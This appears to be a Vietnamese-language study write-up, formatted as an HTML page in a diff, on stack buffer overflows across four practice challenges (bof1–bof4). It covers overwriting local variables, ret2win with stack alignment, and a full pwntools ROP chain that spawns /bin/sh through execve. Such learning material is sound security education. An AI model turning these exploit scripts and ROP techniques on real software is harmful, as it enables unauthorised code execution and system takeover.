@@ -1,0 +1,681 @@
+<!doctype html><html lang="vi"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src https: data:; style-src 'unsafe-inline'; base-uri 'none'; form-action 'none'"><title>1.BOF</title><style>:root{--article-font:'Segoe UI',Arial,sans-serif;--code-font:'Cascadia Code',Consolas,'Liberation Mono',monospace;--article-size:16px;--ink:#30263e;--accent:#5424ac}
+*{box-sizing:border-box}body{font-family:var(--article-font);font-size:var(--article-size);line-height:1.75;color:var(--ink);background:#fffaff;max-width:980px;margin:22px auto;padding:0 24px;overflow-wrap:break-word}h1,h2,h3,h4{font-family:var(--article-font);line-height:1.35;color:var(--accent);margin:1.35em 0 .55em}h1{font-size:1.85em;border-bottom:1px solid #d7c2e9;padding-bottom:.35em}h2{font-size:1.4em}h3{font-size:1.15em}p{margin:.75em 0}a{color:var(--accent)}img{max-width:100%;height:auto;vertical-align:middle}pre{font-family:var(--code-font);font-size:13px;line-height:1.65;background:#242031;color:#f4eafc;padding:14px 16px;border:1px solid #bfa6e0;border-left:3px solid #8254d0;overflow:auto;white-space:pre;overflow-wrap:normal;tab-size:4}code{font-family:var(--code-font);font-size:.9em}pre code{font-size:inherit;white-space:pre}p code,li code,td code{background:#eee2f7;color:#512a86;padding:.12em .25em;overflow-wrap:anywhere} .code-label{font:12px var(--code-font);color:#6b5095;margin-bottom:-.55em} .line-number{display:inline-block;min-width:3.5em;text-align:right;padding-right:1.2em;color:#a599bf;user-select:none}table{border-collapse:collapse;display:block;overflow-x:auto;max-width:100%}td,th{border:1px solid #c8aedc;padding:7px 10px;text-align:left}th{background:#efddf4}blockquote{border-left:3px solid #bca1e8;padding:3px 14px;background:#f6ecfa;margin-left:0}hr{border:0;border-top:1px solid #d7c2e9}mark{background:#f8efa5} @media(max-width:600px){body{padding:0 12px;font-size:15px}}
+
+pre { line-height: 125%; }
+td.linenos .normal { color: inherit; background-color: transparent; padding-left: 5px; padding-right: 5px; }
+span.linenos { color: inherit; background-color: transparent; padding-left: 5px; padding-right: 5px; }
+td.linenos .special { color: #000000; background-color: #ffffc0; padding-left: 5px; padding-right: 5px; }
+span.linenos.special { color: #000000; background-color: #ffffc0; padding-left: 5px; padding-right: 5px; }
+.highlight .hll { background-color: #49483e }
+.highlight { background: #272822; color: #F8F8F2 }
+.highlight .c { color: #959077 } /* Comment */
+.highlight .err { color: #ED007E; background-color: #1E0010 } /* Error */
+.highlight .esc { color: #F8F8F2 } /* Escape */
+.highlight .g { color: #F8F8F2 } /* Generic */
+.highlight .k { color: #66D9EF } /* Keyword */
+.highlight .l { color: #AE81FF } /* Literal */
+.highlight .n { color: #F8F8F2 } /* Name */
+.highlight .o { color: #FF4689 } /* Operator */
+.highlight .x { color: #F8F8F2 } /* Other */
+.highlight .p { color: #F8F8F2 } /* Punctuation */
+.highlight .ch { color: #959077 } /* Comment.Hashbang */
+.highlight .cm { color: #959077 } /* Comment.Multiline */
+.highlight .cp { color: #959077 } /* Comment.Preproc */
+.highlight .cpf { color: #959077 } /* Comment.PreprocFile */
+.highlight .c1 { color: #959077 } /* Comment.Single */
+.highlight .cs { color: #959077 } /* Comment.Special */
+.highlight .gd { color: #FF4689 } /* Generic.Deleted */
+.highlight .ge { color: #F8F8F2; font-style: italic } /* Generic.Emph */
+.highlight .ges { color: #F8F8F2; font-weight: bold; font-style: italic } /* Generic.EmphStrong */
+.highlight .gr { color: #F8F8F2 } /* Generic.Error */
+.highlight .gh { color: #F8F8F2 } /* Generic.Heading */
+.highlight .gi { color: #A6E22E } /* Generic.Inserted */
+.highlight .go { color: #66D9EF } /* Generic.Output */
+.highlight .gp { color: #FF4689; font-weight: bold } /* Generic.Prompt */
+.highlight .gs { color: #F8F8F2; font-weight: bold } /* Generic.Strong */
+.highlight .gu { color: #959077 } /* Generic.Subheading */
+.highlight .gt { color: #F8F8F2 } /* Generic.Traceback */
+.highlight .kc { color: #66D9EF } /* Keyword.Constant */
+.highlight .kd { color: #66D9EF } /* Keyword.Declaration */
+.highlight .kn { color: #FF4689 } /* Keyword.Namespace */
+.highlight .kp { color: #66D9EF } /* Keyword.Pseudo */
+.highlight .kr { color: #66D9EF } /* Keyword.Reserved */
+.highlight .kt { color: #66D9EF } /* Keyword.Type */
+.highlight .ld { color: #E6DB74 } /* Literal.Date */
+.highlight .m { color: #AE81FF } /* Literal.Number */
+.highlight .s { color: #E6DB74 } /* Literal.String */
+.highlight .na { color: #A6E22E } /* Name.Attribute */
+.highlight .nb { color: #F8F8F2 } /* Name.Builtin */
+.highlight .nc { color: #A6E22E } /* Name.Class */
+.highlight .no { color: #66D9EF } /* Name.Constant */
+.highlight .nd { color: #A6E22E } /* Name.Decorator */
+.highlight .ni { color: #F8F8F2 } /* Name.Entity */
+.highlight .ne { color: #A6E22E } /* Name.Exception */
+.highlight .nf { color: #A6E22E } /* Name.Function */
+.highlight .nl { color: #F8F8F2 } /* Name.Label */
+.highlight .nn { color: #F8F8F2 } /* Name.Namespace */
+.highlight .nx { color: #A6E22E } /* Name.Other */
+.highlight .py { color: #F8F8F2 } /* Name.Property */
+.highlight .nt { color: #FF4689 } /* Name.Tag */
+.highlight .nv { color: #F8F8F2 } /* Name.Variable */
+.highlight .ow { color: #FF4689 } /* Operator.Word */
+.highlight .pm { color: #F8F8F2 } /* Punctuation.Marker */
+.highlight .w { color: #F8F8F2 } /* Text.Whitespace */
+.highlight .mb { color: #AE81FF } /* Literal.Number.Bin */
+.highlight .mf { color: #AE81FF } /* Literal.Number.Float */
+.highlight .mh { color: #AE81FF } /* Literal.Number.Hex */
+.highlight .mi { color: #AE81FF } /* Literal.Number.Integer */
+.highlight .mo { color: #AE81FF } /* Literal.Number.Oct */
+.highlight .sa { color: #E6DB74 } /* Literal.String.Affix */
+.highlight .sb { color: #E6DB74 } /* Literal.String.Backtick */
+.highlight .sc { color: #E6DB74 } /* Literal.String.Char */
+.highlight .dl { color: #E6DB74 } /* Literal.String.Delimiter */
+.highlight .sd { color: #E6DB74 } /* Literal.String.Doc */
+.highlight .s2 { color: #E6DB74 } /* Literal.String.Double */
+.highlight .se { color: #AE81FF } /* Literal.String.Escape */
+.highlight .sh { color: #E6DB74 } /* Literal.String.Heredoc */
+.highlight .si { color: #E6DB74 } /* Literal.String.Interpol */
+.highlight .sx { color: #E6DB74 } /* Literal.String.Other */
+.highlight .sr { color: #E6DB74 } /* Literal.String.Regex */
+.highlight .s1 { color: #E6DB74 } /* Literal.String.Single */
+.highlight .ss { color: #E6DB74 } /* Literal.String.Symbol */
+.highlight .bp { color: #F8F8F2 } /* Name.Builtin.Pseudo */
+.highlight .fm { color: #A6E22E } /* Name.Function.Magic */
+.highlight .vc { color: #F8F8F2 } /* Name.Variable.Class */
+.highlight .vg { color: #F8F8F2 } /* Name.Variable.Global */
+.highlight .vi { color: #F8F8F2 } /* Name.Variable.Instance */
+.highlight .vm { color: #F8F8F2 } /* Name.Variable.Magic */
+.highlight .il { color: #AE81FF } /* Literal.Number.Integer.Long */</style></head><body><h1>1.BOF</h1>
+<ul>
+<li><code>Buffer Overflow</code> (BOF) là một lỗ hổng bộ nhớ (<code>memory corruption</code>) xảy ra khi chương trình ghi dữ liệu vượt quá ranh giới đã được cấp phát của một vùng nhớ đệm (buffer). Trong mảng khai thác lỗ hổng phần mềm (Pwn / Binary Exploitation), BOF thường được sử dụng để chiếm quyền điều khiển luồng thực thi (control flow) của chương trình.</li>
+</ul>
+<h2>1.1 Kiến trúc stack frame</h2>
+<p>Trên kiến trúc x86/x64, Stack phát triển từ địa chỉ cao xuống địa chỉ thấp. 1 stack frame điển hình bao gồm các thành phần sau  ( sắp xếp từ địa chỉ thấp đến cao):</p>
+<ul>
+<li>Biến cục bộ (<code>Local Variables / Buffer</code>): Vùng nhớ được cấp phát cho các biến khai báo bên trong hàm hiện tại.</li>
+<li>Saved Frame Pointer (<code>SFP / rbp / ebp</code>): Lưu giá trị thanh ghi <code>rbp/ebp</code> của hàm gọi trước đó, giúp khôi phục ngữ cảnh Stack sau khi hàm hiện tại kết thúc.( lưu lại stack frame của hàm gọi)</li>
+<li>Return Address (<code>RET / rip / eip</code>): Lưu địa chỉ của lệnh tiếp theo cần thực thi ngay sau khi hàm hiện tại trả về (thông qua lệnh ret).<br>
+<img src="https://hackmd.io/_uploads/B1rmXRagGl.png" alt="image"></li>
+</ul>
+<h2>1.2 Cơ chế gây lỗi</h2>
+<p>Lỗi BOF xảy ra khi chương trình nhận dữ liệu đầu vào thông qua các hàm không thực hiện kiểm tra kích thước an toàn, ví dụ như gets(), strcpy(), sprintf(), hoặc cấu hình sai trong read().</p>
+<p>Nếu một biến (buffer) được cấp phát bộ nhớ là 64 bytes, nhưng đầu vào được đẩy vào là 100 bytes, 36 bytes dư thừa sẽ không bị loại bỏ mà tiếp tục được ghi tràn lên các vùng nhớ liền kề có địa chỉ cao hơn trên Stack. Quá trình ghi đè tuần tự này sẽ làm thay đổi và phá hủy dữ liệu của SFP và RET.</p>
+<h1>bof1</h1>
+<p><img src="https://hackmd.io/_uploads/H1XtWC6xfe.png" alt="image"><br>
+Chương trình cấp phát biến buf có 16 bytes nhưng lại đọc đến 48 bytes , do đó dữ liệu sẽ đi tiếp khỏi buf và ghi đè lên <code>v5</code>, <code>v6</code>, <code>v7</code>.<br>
+Chương trình cần làm cả 3 biến trên khác 0 , mở shell.<br>
+Ta có sơ đồ stack</p>
+<div class="code-label">cpp</div><pre class="highlight"><code><span class="line-number">1</span><span class="w">          </span><span class="err">┌─────────────────────┐</span>
+<span class="line-number">2</span><span class="n">rbp</span><span class="mh">-0x30</span><span class="w">  </span><span class="err">│</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">16</span><span class="p">]</span><span class="w">             </span><span class="err">│</span><span class="w">  </span><span class="mi">16</span><span class="w"> </span><span class="n">byte</span><span class="w"> </span><span class="n">đầu</span>
+<span class="line-number">3</span><span class="w">          </span><span class="err">├─────────────────────┤</span>
+<span class="line-number">4</span><span class="n">rbp</span><span class="mh">-0x20</span><span class="w">  </span><span class="err">│</span><span class="w"> </span><span class="n">v5</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">c</span><span class="w">              </span><span class="err">│</span><span class="w">  </span><span class="mi">8</span><span class="w"> </span><span class="n">byte</span><span class="w"> </span><span class="n">tiếp</span><span class="w"> </span><span class="n">theo</span>
+<span class="line-number">5</span><span class="w">          </span><span class="err">├─────────────────────┤</span>
+<span class="line-number">6</span><span class="n">rbp</span><span class="mh">-0x18</span><span class="w">  </span><span class="err">│</span><span class="w"> </span><span class="n">v6</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">b</span><span class="w">              </span><span class="err">│</span><span class="w">  </span><span class="mi">8</span><span class="w"> </span><span class="n">byte</span><span class="w"> </span><span class="n">tiếp</span><span class="w"> </span><span class="n">theo</span>
+<span class="line-number">7</span><span class="w">          </span><span class="err">├─────────────────────┤</span>
+<span class="line-number">8</span><span class="n">rbp</span><span class="mh">-0x10</span><span class="w">  </span><span class="err">│</span><span class="w"> </span><span class="n">v7</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">a</span><span class="w">              </span><span class="err">│</span><span class="w">  </span><span class="mi">8</span><span class="w"> </span><span class="n">byte</span><span class="w"> </span><span class="n">tiếp</span><span class="w"> </span><span class="n">theo</span>
+<span class="line-number">9</span><span class="w">          </span><span class="err">├─────────────────────┤</span>
+<span class="line-number">10</span><span class="n">rbp</span><span class="mh">-0x08</span><span class="w">  </span><span class="err">│</span><span class="w"> </span><span class="n">padding</span><span class="w">             </span><span class="err">│</span>
+<span class="line-number">11</span><span class="n">rbp</span><span class="mh">-0x04</span><span class="w">  </span><span class="err">│</span><span class="w"> </span><span class="n">v8</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">số</span><span class="w"> </span><span class="n">byte</span><span class="w"> </span><span class="n">read</span><span class="w">   </span><span class="err">│</span>
+<span class="line-number">12</span><span class="n">rbp</span><span class="w">       </span><span class="err">├─────────────────────┤</span>
+<span class="line-number">13</span><span class="w">          </span><span class="err">│</span><span class="w"> </span><span class="n">saved</span><span class="w"> </span><span class="n">rbp</span><span class="w">           </span><span class="err">│</span>
+<span class="line-number">14</span><span class="n">rbp</span><span class="o">+</span><span class="mh">0x08</span><span class="w">  </span><span class="err">│</span><span class="w"> </span><span class="n">saved</span><span class="w"> </span><span class="n">rip</span><span class="w">           </span><span class="err">│</span>
+<span class="line-number">15</span><span class="w">          </span><span class="err">└─────────────────────┘</span></code></pre>
+<p>Để quan sát , ta sẽ dùng gdb<br>
+<img src="https://hackmd.io/_uploads/HkMOdA6eMl.png" alt="image"><br>
+Đặt breakpoint ở ngay sau hàm read vừa được thực thi.<br>
+<code>b *main+92</code>, nhấn <code>r</code> , nhập 40 byte A :<br>
+<img src="https://hackmd.io/_uploads/HkEFK0TxGe.png" alt="image"><br>
+Ta có thanh ghi <code>rbp</code> = <code>0x00007fffffffda90</code><br>
+=&gt; <code>0x00007fffffffda60</code> = <code>[rbp-0x30]</code><br>
+=&gt; Có thể thấy các biến buf chứa đầy các byte <code>A</code>.</p>
+<ul>
+<li>v5 (<code>[rbp-0x20]</code>): Tương đương địa chỉ: <code>0x00007fffffffda70</code> .</li>
+<li>v6 ( <code>[rbp-0x18]</code>), địa chỉ tương tương <code>0x00007fffffffda90</code>  - <code>0x18</code> = <code>0x00007fffffffda78</code></li>
+</ul>
+<p>Tương tự ta có</p>
+<pre class="highlight"><code>c = v5 = 0x4141414141414141   khác 0
+b = v6 = 0x4141414141414141   khác 0
+a = v7 = 0x00000a4141414141   khác 0</code></pre>
+<p>=&gt; thỏa mãn yêu cầu</p>
+<h1>bof2</h1>
+<p><img src="https://hackmd.io/_uploads/B1HpWTCxfg.png" alt="image"><br>
+Tương tự bài trên , nhưng yêu cầu các giá trị cụ thể cho v5, v6, v7.<br>
+Đầu tiên ta cần lấp đầy biến buf[16], rồi dùng <code>x/gx </code> để tìm địa chỉ của các v5, v6,v7.<br>
+Ví dụ :<br>
+<img src="https://hackmd.io/_uploads/SJB5waAlzx.png" alt="Screenshot 2026-06-04 155217"></p>
+<p>Để tạo pattern dùng <code>creat pattern 0x40</code> , Lệnh <code>pattern search 0x7fffffffe050</code> tự động trích xuất giá trị tại địa chỉ đó (<code>0x6161616161616163</code>) và tìm kiếm nó trong chuỗi pattern ban đầu đã được tạo ra =&gt; Hiện offset 16 =&gt; chuỗi con <code>caaaaaaa</code> bắt đầu xuất hiện tại byte thứ 16<br>
+payload :<br>
+<img src="https://hackmd.io/_uploads/HkiJPTRxMx.png" alt="image"><br>
+Trong đó <code>p64</code> là Hàm lấy một giá trị số nguyên và chuyển đổi nó thành dạng nhị phân 8-byte thô.</p>
+<h1>bof3</h1>
+<p><img src="https://hackmd.io/_uploads/SkUlRTRefg.png" alt="image"><br>
+Buf có 32 byte nhưng nhận 48 byte =&gt; cho phép ghi đè bao gồm 8 bytes Saved RBP và 8 bytes Saved RIP), ở bài này ta sẽ cần nhảy đến hàm win<br>
+Ở đây mình gửi 48 bytes cho chương trình .<br>
+<img src="https://hackmd.io/_uploads/SyUrjJybMx.png" alt="image"><br>
+Sau lệnh <code>leave</code> (thực hiện hai thao tác: <code>mov rsp, rbp</code> và <code>pop rbp</code>), thanh ghi <code>rbp</code> bị ghi đè bởi 8 bytes :<code>0x6161616161616165</code> tại offset 40.<br>
+<img src="https://hackmd.io/_uploads/Skiankk-fl.png" alt="image"></p>
+<div class="code-label">gdb</div><pre class="highlight"><code><span class="line-number">1</span>gef➤  pattern search 0x00007fffffffdae8
+<span class="line-number">2</span>[+] Searching for &#39;6661616161616161&#39;/&#39;6161616161616166&#39; with period=8
+<span class="line-number">3</span>[+] Found at offset 40 (little-endian search) likely
+<span class="line-number">4</span>gef➤</code></pre>
+<p>Sau đó tại lệnh <code>RET</code> (thực hiện thao tác: <code>pop rip</code>) (lấy giá trị tại đỉnh Stack <code>$rsp</code> đưa vào thanh ghi điều khiển luồng lệnh <code>$rip</code>) =&gt; ta sẽ ghi đè bằng địa chỉ hàm win<br>
+Payload:<br>
+<img src="https://hackmd.io/_uploads/BJ8rpZ1bzx.png" alt="image"><br>
+Trong đó:</p>
+<ul>
+<li><code>exe =  ELF(&quot;./bof3&quot;)</code> : phân tích cấu trúc file elf</li>
+<li><code>exe.sym['win'] + 5</code> : lấy địa chỉ cơ sở của hàm win + thêm 5 bytes (<code>Stack Alignment</code> (căn chỉnh Stack về biên 16-byte) nhằm ngăn chặn lỗi <code>SIGSEGV</code> do tập lệnh <code>SSE</code>).</li>
+</ul>
+<h2>stack alignment</h2>
+<p>Trên kiến trúc x86_64, Stack Alignment là quy tắc yêu cầu địa chỉ bộ nhớ chứa trong thanh ghi đỉnh stack ($rsp) phải được căn chỉnh theo biên 16-byte (16-byte boundary) trước khi thực hiện một lệnh gọi hàm (lệnh call).<br>
+Khi ta thực thi kỹ thuật <code>Ret2Win</code> để điều hướng luồng chương trình nhảy vào một hàm tự định nghĩa (ví dụ: hàm win), hàm này sau đó thường gọi tiếp các hàm thuộc thư viện chuẩn C <code>(glibc)</code> như <code>system()</code> hoặc <code>printf()</code>.</p>
+<ul>
+<li>Tập lệnh SIMD: Các phiên bản glibc hiện đại trên 64-bit sử dụng các bộ tập lệnh vector nâng cao (SSE/AVX) để tối ưu hóa hiệu suất.</li>
+<li>Lệnh xmm (movaps): Trong quá trình thực thi, glibc sử dụng các lệnh như movaps để di chuyển dữ liệu vào các thanh ghi 128-bit (XMM0, XMM1,...). Cấu trúc vi kiến trúc của CPU quy định ngặt nghèo rằng lệnh movaps chỉ hoạt động trên các địa chỉ bộ nhớ đã được căn chỉnh 16-byte.</li>
+<li>Lỗi phát sinh: Nếu <code>$rsp</code> không chia hết cho 16 (ví dụ: kết thúc bằng 0x...78 hoặc phép chia địa chỉ cho 16 có phần dư), CPU sẽ lập tức phát sinh ngoại lệ phần cứng (General Protection Fault), dẫn đến lỗi <code>Segmentation fault (SIGSEGV)</code> và làm sập chương trình.</li>
+</ul>
+<h2>Lí do gây sập.</h2>
+<ul>
+<li>Sau khi khai thác tràn bộ đệm và ghi đè thành công <code>Return Address</code> (Saved RIP) bằng địa chỉ hàm win, lệnh ret được kích hoạt. Tại khoảnh khắc vừa bước vào hàm win, <code>$rsp</code> đang ở trạng thái chuẩn (chia hết cho 16).</li>
+<li>Tuy nhiên, mọi hàm khi được biên dịch thường bắt đầu bằng một chuỗi lệnh mở đầu (Function Prologue), điển hình là lệnh push rbp.</li>
+<li>Lệnh push rbp sẽ đẩy giá trị 8-byte của thanh ghi <code>$rbp</code> lên stack, khiến địa chỉ <code>$rsp</code> bị trừ đi 8 byte.</li>
+<li>Lúc này, $rsp từ trạng thái chia hết cho 16 bị lệch đi 8 byte (trở thành không chia hết cho 16). Khi hàm <code>win</code> tiếp tục gọi <code>system()</code>, lỗi crash sẽ xảy ra.</li>
+</ul>
+<p>Để khắc phục , ta sẽ bỏ qua lệnh push rbp, thanh ghi <code>$rsp</code> không bị trừ đi 8 bytes =&gt; shell thực hiện thành công.</p>
+<h1>bof4</h1>
+<h2>ROPchain</h2>
+<p>ROP (Return-Oriented Programming) Chain là một kỹ thuật khai thác lỗ hổng bộ nhớ nâng cao, được sử dụng để vượt qua cơ chế bảo vệ bộ nhớ <code>NX</code> (Non-Executable Stack) hoặc <code>DEP</code> (Data Execution Prevention) bằng cách tái sử dụng tuần tự các đoạn mã thực thi hợp lệ đã có sẵn trong bộ nhớ chương trình.<br>
+Trong môi trường bị bảo vệ bởi bit NX, kẻ tấn công không thể chèn và thực thi mã độc (Shellcode) trực tiếp trên Stack. Thay vào đó, kỹ thuật ROP tận dụng các đoạn mã nhỏ nằm rải rác trong vùng không gian bộ nhớ có đặc quyền thực thi (như phân vùng .text của chương trình hoặc các thư viện động như libc).</p>
+<ul>
+<li>Các đoạn mã nhỏ này được gọi là Gadget.</li>
+<li>Về cấu trúc, Gadget bao gồm một vài lệnh Assembly cơ bản (như thiết lập thanh ghi, tính toán toán học) và bắt buộc phải kết thúc bằng lệnh ret (Return).</li>
+<li>Ví dụ về một Gadget phổ biến: pop rdi; ret hoặc mov rax, 0x3b; ret</li>
+</ul>
+<p>Khởi nguồn của <code>ROP Chain</code> dựa vào bản chất cách CPU xử lý lệnh ret. Lệnh ret thực chất là thao tác <code>pop rip</code> - lấy giá trị 8-byte hiện hành tại đỉnh Stack (<code>rsp</code>) và nạp nó vào thanh ghi điều khiển luồng lệnh (<code>rip</code>).<br>
+Cấu trúc payload trên stack : bằng cách dùng bof, ta có thể  ghi đè lên địa chỉ trả về của hàm (Saved RIP). Phía sau vị trí đó, kẻ tấn công lấp đầy Stack bằng một chuỗi (chain) chứa chính xác địa chỉ bộ nhớ của các Gadget cần gọi, xen kẽ với các giá trị (tham số) tương ứng cho các Gadget đó.</p>
+<h2>luyện tập</h2>
+<p><img src="https://hackmd.io/_uploads/HkL5Uz1-Mx.png" alt="image"><br>
+Vì bài này không có hàm system , mục tiêu của ta là điều khiển luồng thực thi để gọi 1 <code>System Call</code>, , cụ thể là <code>execve(&quot;/bin/sh&quot;, NULL, NULL)</code> để mở một shell, trên  System V ABI trên kiến trúc <code>x86_64</code>, để thực thi <code>syscall execve</code>, cần thiết lập trạng thái các thanh ghi như sau:</p>
+<div class="code-label">gdb</div><pre class="highlight"><code><span class="line-number">1</span>$rax = 0x3b (Số hiệu của syscall execve).
+<span class="line-number">2</span>$rdi = Địa chỉ bộ nhớ trỏ đến chuỗi ký tự &quot;/bin/sh\x00&quot;.
+<span class="line-number">3</span>$rsi = 0x0 (NULL).
+<span class="line-number">4</span>$rdx = 0x0 (NULL).
+<span class="line-number">5</span>Thực thi lệnh syscall</code></pre>
+<h3>Tìm các rop</h3>
+<p>Sử dụng lệnh vmmap để truy xuất Virtual Memory Space của file elf này để có thể xác định nơi chèn payload(Cần tìm nơi còn tĩnh và trống).<br>
+<img src="https://hackmd.io/_uploads/r1-3aMyZzg.png" alt="image"></p>
+<p><img src="https://hackmd.io/_uploads/SyHmqM1ZGx.png" alt="image"><br>
+check thấy có  <code>NX</code> ( Stack không có quyền thực thi (x). Do đó, kỹ thuật chèn Shellcode trực tiếp lên Stack bị vô hiệu hóa).<br>
+Dùng <code>ROPgadget</code> để tìm các gadget để điều khiển thanh ghi <code>rdi</code>, <code>rsi</code>,<code>rdx</code>, <code>rax</code>.<br>
+<img src="https://hackmd.io/_uploads/ryr2QXkZGe.png" alt="Screenshot 2026-06-04 231110"><br>
+<img src="https://hackmd.io/_uploads/SkHhmXyWMe.png" alt="Screenshot 2026-06-04 231023"><br>
+<img src="https://hackmd.io/_uploads/SkIkNXkbMg.png" alt="image"><br>
+ta sẽ cần xem xét xem nên chọn cái nào<br>
+<img src="https://hackmd.io/_uploads/rk5AVmk-ze.png" alt="image"><br>
+Sau khi phân tích , ta không có chuỗi <code>/bin/sh</code> không có sẵn, Ta cần tìm 1 vùng nhớ tĩnh có quyền đọc ghi, ta sẽ dùng ở đây :<br>
+<img src="https://hackmd.io/_uploads/S1Olv7yZzg.png" alt="image"><br>
+<img src="https://hackmd.io/_uploads/HJhLwm1-Mx.png" alt="image"><br>
+Lệnh <code>x/50xg 0x0000000000406000</code> : lệnh này sẽ in ra 50 giá trị bắt đầu từ địa chỉ bộ nhớ <code>0x0000000000406000</code>.<br>
+<img src="https://hackmd.io/_uploads/H1oqwQybfl.png" alt="image"><br>
+=&gt; chọn <code>0x406c80</code> làm nơi để chuỗi.<br>
+Tiếp theo ta cần tính số byte để ghi đè lên <code>saved_rip</code>, gửi <code>0x200</code> byte rồi lấy offset<br>
+<img src="https://hackmd.io/_uploads/BynKuXJWGg.png" alt="image"><br>
+vậy nó ở offset 88.</p>
+<h2>payload</h2>
+<p>Đến đây thì ta đã có đủ các ROP rồi , ta sẽ dùng rdi để trỏ  vào cái  vùng nhớ trống kia để chứa chuỗi.<br>
+Cuối cùng là set up giá trị cho các thanh ghi để thực thi <code>execve(&quot;/bin/sh&quot;, 0 ,0)</code>.<br>
+Giải thích lí do tại sao lệnh <code>p64(pop_rdi) + p64(rw_section)</code> nó là khiến<code> rdi = rw_section</code> :</p>
+<ul>
+<li>Lệnh pop rdi sẽ lấy 8 byte hiện tại ở đỉnh ngăn xếp (stack) nạp vào thanh ghi rdi,.</li>
+<li>Sau khi thực thi pop, thanh ghi rsp (Stack Pointer) tự động tịnh tiến thêm 8 bytes, trỏ đến giá trị tiếp theo.</li>
+<li>Thanh ghi rip (Instruction Pointer - con trỏ lệnh) chỉ bị thay đổi giá trị khi CPU thực thi lệnh ret. Bản chất của lệnh ret là pop rip, tức là lấy 8 byte hiện tại ở đỉnh stack nạp vào rip để xác định lệnh tiếp theo cần chạy.</li>
+</ul>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="ch">#! /usr/bin/python3</span>
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="line-number">4</span>
+<span class="line-number">5</span><span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s2">&quot;./bof4&quot;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">6</span><span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">&#39;./bof4&#39;</span><span class="p">)</span>
+<span class="line-number">7</span>
+<span class="line-number">8</span><span class="n">pop_rdi</span> <span class="o">=</span> <span class="mh">0x000000000040220e</span>
+<span class="line-number">9</span><span class="n">pop_rsi</span> <span class="o">=</span> <span class="mh">0x00000000004015ae</span>
+<span class="line-number">10</span><span class="n">pop_rdx</span> <span class="o">=</span> <span class="mh">0x00000000004043e4</span>
+<span class="line-number">11</span><span class="n">pop_rax</span> <span class="o">=</span> <span class="mh">0x0000000000401001</span>
+<span class="line-number">12</span><span class="n">syscall</span> <span class="o">=</span> <span class="mh">0x000000000040132e</span>
+<span class="line-number">13</span><span class="n">rw_section</span> <span class="o">=</span> <span class="mh">0x406c80</span>
+<span class="line-number">14</span><span class="c1"># system(&quot;/bin/sh&quot;)</span>
+<span class="line-number">15</span><span class="c1"># execve(&quot;/bin/sh&quot;,0 ,0 )</span>
+<span class="line-number">16</span><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">88</span>
+<span class="line-number">17</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">rw_section</span><span class="p">)</span>
+<span class="line-number">18</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">&#39;gets&#39;</span><span class="p">])</span>  <span class="c1"># nhap vao chuoi /bin/sh </span>
+<span class="line-number">19</span>
+<span class="line-number">20</span><span class="c1"># thuc thi lai ham main</span>
+<span class="line-number">21</span><span class="c1"># payload += p64(exe.sym[&#39;main&#39;]) </span>
+<span class="line-number">22</span><span class="c1"># p.sendlineafter(b&#39;something: &#39;, payload)</span>
+<span class="line-number">23</span><span class="c1"># thuc thi lệnh execve(&quot;/bin/sh&quot;,0 ,0 )</span>
+<span class="line-number">24</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">rw_section</span><span class="p">)</span> <span class="c1"># sửa lại thanh ghi rdi trỏ đến chuỗi </span>
+<span class="line-number">25</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rsi</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+<span class="line-number">26</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rdx</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+<span class="line-number">27</span><span class="n">payload</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;B&#39;</span> <span class="o">*</span> <span class="mh">0x28</span>          <span class="c1"># trong chương trình có đoạn add rsp, 0x28 : cần cho nó nhảy qua cái này</span>
+<span class="line-number">28</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rax</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x3b</span><span class="p">)</span>
+<span class="line-number">29</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">syscall</span><span class="p">)</span>
+<span class="line-number">30</span>
+<span class="line-number">31</span><span class="nb">input</span><span class="p">()</span>
+<span class="line-number">32</span><span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;something: &#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="line-number">33</span>
+<span class="line-number">34</span><span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh&#39;</span><span class="p">)</span>
+<span class="line-number">35</span>
+<span class="line-number">36</span>
